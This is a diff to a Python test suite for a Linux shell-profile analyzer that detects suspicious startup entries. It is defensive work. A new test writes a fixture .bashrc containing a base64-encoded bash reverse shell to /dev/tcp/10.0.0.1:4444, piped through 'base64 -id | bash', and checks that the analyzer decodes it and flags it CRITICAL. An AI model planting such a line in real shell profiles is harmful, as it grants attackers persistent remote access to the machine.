@@ -18,10 +18,9 @@ from __future__ import annotations
 import tempfile
 from pathlib import Path
 
+from src.utils.linux_heuristics import decode_inline_base64 as extract_and_decode_base64
 from src.utils.linux_shell_profiles import (
-    LinuxShellProfilesParser,
     analyze_shell_profiles,
-    extract_and_decode_base64,
     extract_user_from_path,
     is_hidden_path_execution,
     is_system_profile_path,
@@ -224,7 +223,7 @@ def test_system_profile_points_to_user_home():
         )
 
         target = AnalysisTarget(root_path=str(root))
-        findings = LinuxShellProfilesParser.parse(target)
+        findings = analyze_shell_profiles(target)
 
         assert len(findings) == 2
         for f in findings:
@@ -302,13 +301,13 @@ def test_base64_quoted_and_fallback_extraction():
 
 def test_edge_cases_and_error_handling():
     """Test invalid base64 and edge cases in path parsing."""
-    from src.utils.linux_shell_profiles import _try_b64decode
+    from src.utils.linux_heuristics import try_decode_base64_str
 
-    assert _try_b64decode("") is None
-    assert _try_b64decode("abc") is None  # length < 4
-    assert _try_b64decode("????") is None  # invalid base64
-    assert _try_b64decode("AAAA") is None  # unprintable control chars (all null bytes)
-    assert _try_b64decode("aGVsbG8=") == "hello"  # valid with padding
+    assert try_decode_base64_str("") is None
+    assert try_decode_base64_str("abc") is None  # length < 8
+    assert try_decode_base64_str("????????") is None  # invalid base64
+    assert try_decode_base64_str("AAAAAAAA") is None  # unprintable control chars
+    assert try_decode_base64_str("aGVsbG8=") == "hello"  # valid with padding
 
     assert extract_user_from_path("/opt/custom/.profile") == "root"
 
@@ -319,3 +318,19 @@ def test_nonexistent_or_unreadable_file(monkeypatch):
     target.virtual_paths["/etc/profile"] = "/nonexistent/profile"
     findings = analyze_shell_profiles(target)
     assert len(findings) == 0
+
+
+def test_shell_profile_base64_id_and_decoded_reverse_shell(tmp_path):
+    """base64 -id pipelines decode and nested reverse shells escalate to CRITICAL."""
+    import base64
+
+    payload = base64.b64encode(b"bash -i >& /dev/tcp/10.0.0.1/4444 0>&1").decode()
+    bashrc = tmp_path / ".bashrc"
+    bashrc.write_text(f"echo '{payload}' | base64 -id | bash\n", encoding="utf-8")
+
+    target = AnalysisTarget(virtual_paths={"/home/alice/.bashrc": str(bashrc)})
+    findings = analyze_shell_profiles(target)
+    assert len(findings) == 1
+    assert findings[0].decoded_payload == "bash -i >& /dev/tcp/10.0.0.1/4444 0>&1"
+    assert "REVERSE_SHELL_PATTERN" in findings[0].details["flags"]
+    assert findings[0].risk_level == RiskLevel.CRITICAL
